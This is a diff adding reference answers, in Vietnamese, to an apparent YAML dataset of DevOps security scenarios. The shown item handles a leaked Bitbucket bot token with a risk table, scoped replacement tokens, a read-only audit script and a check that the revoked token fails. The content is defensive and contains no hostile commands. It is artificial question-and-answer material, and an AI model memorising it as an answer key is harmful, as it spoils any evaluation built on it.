+          3. **Quy trình Rollback bất biến (Instant Digest Rollback)**: Khi cần phục hồi bản trước đó, không chạy lại pipeline build từ branch cũ mà re-deploy trực tiếp `image_digest` từ `release-manifest.json` của lần phát hành đạt chuẩn gần nhất (hoặc dùng nút Redeploy trên Bitbucket Deployments trỏ đúng `pipeline_uuid` đã kiểm chứng).
+          4. **Thực hành mở rộng**: Bổ sung chữ ký artifact (ví dụ Cosign ký trực tiếp lên `IMAGE_DIGEST`) và cấu hình Admission Controller trên Kubernetes từ chối mọi Pod khai báo tag khả biến không gắn `@sha256:...`.
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Một tài khoản bot Bitbucket được dùng để tạo pull request tự động, đọc repository phụ thuộc và cập nhật trạng thái build từ hệ thống CI bên ngoài. Sau khi log của một runner bị chia sẻ sai phạm vi, đội bảo mật nghi ngờ token của bot đã lộ; token hiện có quyền ghi trên nhiều repository và không rõ những webhook hay job nào đang phụ thuộc nó. Nhóm cần đánh giá phạm vi ảnh hưởng, chứng cứ hoạt động của tài khoản, rủi ro gián đoạn khi thay credential và yêu cầu kiểm toán để xác nhận quyền truy cập không mong muốn đã được kiểm soát."
         resolve: "Thực hiện quy trình ứng phó sự cố lộ token theo thứ tự ưu tiên rủi ro: (1) Rà soát ngay nhật ký kiểm toán workspace/repository của Bitbucket, lịch sử tạo PR, commit và thay đổi cấu hình webhook dưới danh nghĩa tài khoản bot từ thời điểm log runner bị chia sẻ sai để xác định có truy cập trái phép hay không; (2) Kiểm kê toàn bộ CI job và webhook đang phụ thuộc token này, thay thế bằng các Access Token phân tách theo từng repository và nhiệm vụ tối thiểu (chỉ đọc repo phụ thuộc, chỉ cập nhật build status, hoặc chỉ tạo PR ở repo đích) rồi thu hồi hoàn toàn token cũ (thu hồi khẩn cấp ngay nếu phát hiện dấu hiệu lạm dụng); (3) Xóa log bị lộ khỏi nơi chia sẻ sai phạm vi và xác minh lại danh sách token hoạt động cùng hành vi bất thường sau khi xoay vòng."
         knowledge: "Tài khoản bot sử dụng một token có quyền ghi trên nhiều repository tạo ra bán kính ảnh hưởng rộng khi lộ lọt và gây rủi ro gián đoạn dây chuyền khi phải thu hồi gấp nếu không có bản đồ phụ thuộc. Quản trị credential tự động an toàn đòi hỏi tách nhỏ token theo đặc quyền tối thiểu, ghi nhận nơi sử dụng và kết hợp nhật ký kiểm toán khi xoay vòng."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          #### Phản ví dụ: Một bot dùng chung một token đa quyền trên nhiều repository
+          ```text
+          [TRƯỚC ĐÂY - Shared Over-Privileged Bot Token]
+          1 Credential duy nhất (<EXAMPLE_SHARED_BOT_TOKEN>, scope: repo:write + pullrequest:write + webhook + account trên N repo)
+            ├── Jenkins / External CI job A (cập nhật build status trên repo-core, repo-web)
+            ├── Dependency fetcher job B (clone/read repo-shared-sdk)
+            ├── Auto-PR bot C (tạo PR nâng version trên repo-app)
+            └── Log của Runner X (lộ token dạng plaintext khi debug biến môi trường)
+          ```
+
+          #### Bảng đánh giá rủi ro & gián đoạn khi sự cố xảy ra
+          | Chiều đánh giá | Thực trạng phản ví dụ | Hệ quả khi lộ hoặc thu hồi gấp |
+          |---|---|---|
+          | **Blast Radius (Bán kính ảnh hưởng)** | Token có quyền ghi, tạo PR và chỉnh webhook trên nhiều repository | Kẻ tấn công có thể chèn commit/PR độc hại, đọc repo nội bộ hoặc gắn webhook rò rỉ payload ở mọi repo bot truy cập được |
+          | **Khả năng truy vết phụ thuộc** | Không có danh mục ánh xạ `token -> CI job / webhook` | Thu hồi mù có nguy cơ làm chết dây chuyền build status check (kẹt merge PR) hoặc đứt job clone thư viện phụ thuộc |
+          | **Chiến lược thay thế** | Nếu chưa điều tra đã thu hồi ngay mà không có token thay thế hoặc ngược lại chần chừ thu hồi khi đang bị khai thác | Cần phân loại ngay: có dấu hiệu lạm dụng -> **thu hồi khẩn cấp trước**, chấp nhận gián đoạn ngắn; chưa thấy lạm dụng -> kiểm kê song song & cắt chuyển nhanh theo cửa sổ ngắn |
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          #### 2.1. Kiến trúc mục tiêu (Before -> After tách đặc quyền tối thiểu theo từng repo)
+          ```text
+          [SAU KHI KHẮC PHỤC - Scoped Repository Access Tokens]
+          Token cũ <EXAMPLE_SHARED_BOT_TOKEN>  ===> THU HỒI (Revoked) + Xóa log lộ
+            ├── <EXAMPLE_TOKEN_READ_SDK>      -> Repository Access Token trên repo-shared-sdk (chỉ quyền: repository:read)
+            ├── <EXAMPLE_TOKEN_BUILD_STATUS>  -> Repository Access Token trên repo-core       (chỉ quyền: pipeline/commit-status update, KHÔNG push code)
+            └── <EXAMPLE_TOKEN_AUTOPR_APP>    -> Repository Access Token trên repo-app        (chỉ quyền: pullrequest:write, giới hạn branch bot/* qua Branch Restrictions)
+          ```
+
+          #### 2.2. Kịch bản thu thập chứng cứ kiểm toán trước và sau thu hồi (`audit_bot_activity.py`)
+          Script dưới đây rà soát hoạt động PR, commit gần nhất, cấu hình webhook (phát hiện webhook lạ mới thêm) và đối chiếu thời điểm log runner bị lộ:
+
+          ```python
+          import os
+          import urllib.request
+          import json
+          from datetime import datetime, timezone
+
+          WORKSPACE = os.environ.get("BITBUCKET_WORKSPACE", "<EXAMPLE_WORKSPACE>")
+          REPOS = ["repo-shared-sdk", "repo-core", "repo-app"]
+          ADMIN_TOKEN = os.environ.get("BB_AUDIT_TOKEN", "<EXAMPLE_AUDIT_READ_TOKEN>")
+          INCIDENT_TIME = "2026-04-09T14:00:00Z"
+
+          def bb_get(path: str) -> dict:
+              req = urllib.request.Request(
+                  f"https://api.bitbucket.org/2.0/{path}",
+                  headers={"Authorization": f"Bearer {ADMIN_TOKEN}", "Accept": "application/json"},
+              )
+              with urllib.request.urlopen(req, timeout=15) as resp:
+                  return json.loads(resp.read().decode("utf-8"))
+
+          def inspect_repo(repo: str) -> dict:
+              hooks = bb_get(f"repositories/{WORKSPACE}/{repo}/hooks?pagelen=50").get("values", [])
+              prs = bb_get(f"repositories/{WORKSPACE}/{repo}/pullrequests?state=OPEN&pagelen=20").get("values", [])
+              return {
+                  "repo": repo,
+                  "hooks": [
+                      {"uuid": h.get("uuid"), "url": h.get("url"), "active": h.get("active"), "events": h.get("events")}
+                      for h in hooks
+                  ],
+                  "recent_open_prs": [
+                      {"id": p.get("id"), "title": p.get("title"), "author": p.get("author", {}).get("display_name"), "created_on": p.get("created_on")}
+                      for p in prs if p.get("created_on", "") >= INCIDENT_TIME
+                  ],
+              }
+
+          if __name__ == "__main__":
+              report = {
+                  "generated_at": datetime.now(timezone.utc).isoformat(),
+                  "incident_baseline": INCIDENT_TIME,
+                  "repositories": [inspect_repo(r) for r in REPOS],
+              }
+              print(json.dumps(report, indent=2, ensure_ascii=False))
+          ```
+
+          #### 2.3. Bảng kiểm kê phụ thuộc & xoay vòng có kiểm soát (`credential-inventory.yaml`)
+          ```yaml
+          incident_id: INC-BB-TOKEN-2026-04
+          compromised_identity: "ci-automation-bot"
+          revocation_policy: "immediate_if_ioc_found_else_staged_cutover_under_30m"
+          replacement_tokens:
+            - target_repository: "<EXAMPLE_WORKSPACE>/repo-shared-sdk"
+              consumer_system: "External CI - Dependency Fetcher"
+              secret_vault_path: "secret/ci/bitbucket/repo-shared-sdk-ro"
+              scopes:
+                - "repository"
+              permissions: "read-only"
+              status: "rotated"
+            - target_repository: "<EXAMPLE_WORKSPACE>/repo-core"
+              consumer_system: "External CI - Build Status Reporter"
+              secret_vault_path: "secret/ci/bitbucket/repo-core-status"
+              scopes:
+                - "repository:write_statuses"
+              permissions: "status-only"
+              status: "rotated"
+            - target_repository: "<EXAMPLE_WORKSPACE>/repo-app"
+              consumer_system: "Dependency Auto-PR Bot"
+              secret_vault_path: "secret/ci/bitbucket/repo-app-pr"
+              scopes:
+                - "pullrequest:write"
+              branch_restriction_target: "bot/*"
+              status: "rotated"
+          cleanup_actions:
+            - "Thu hồi token cũ trên Bitbucket Workspace/Account Settings"
+            - "Xóa toàn bộ log runner đã chia sẻ sai phạm vi và xóa cache/artifact chứa log"
+            - "Bật log masking cho biến môi trường chứa token trên toàn bộ runner"
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          1. **Kiểm chứng token cũ đã mất hiệu lực hoàn toàn (kỳ vọng HTTP `401 Unauthorized`)**:
+             ```bash
+             curl -i -sS -H "Authorization: Bearer <EXAMPLE_REVOKED_BOT_TOKEN>" \
+               "https://api.bitbucket.org/2.0/repositories/<EXAMPLE_WORKSPACE>/repo-core" | head -n 1
+             ```
+             Nếu vẫn trả về `200 OK`, chứng tỏ còn App Password, Access Token hoặc OAuth consumer khác thuộc cùng bot chưa được thu hồi.
+          2. **Kiểm chứng ranh giới đặc quyền tối thiểu của token mới (Negative Test)**:
+             Thử dùng `<EXAMPLE_TOKEN_READ_SDK>` (chỉ đọc `repo-shared-sdk`) gọi API tạo PR hoặc đọc `repo-app` phải bị từ chối với `401`/`403 Forbidden`, xác nhận đã cô lập hoàn toàn blast radius giữa các repository.
+          3. **Đối chiếu kiểm toán sau sự cố (Post-Incident Audit)**:
+             - Kiểm tra Workspace Audit Logs trong Bitbucket Administration để xác nhận không có SSH key mới, webhook mới hay thành viên lạ được thêm trong khoảng `[T_leak, T_revoke]`.
+             - Xác minh các CI job phụ thuộc (build status check, auto-PR, clone SDK) đều chạy xanh trở lại với token mới trong Vault/Repository Variables (`Secured`).
+          4. **Thực hành mở rộng**: Chuyển đổi các kết nối CI bên ngoài sang OIDC (OpenID Connect) hoặc short-lived token theo từng pipeline run nếu hệ thống hỗ trợ, kết hợp lịch xoay vòng định kỳ 90 ngày và quét bí mật (secret scanning) trước khi xuất log runner.
         readmeRelated:
           anchorList: []
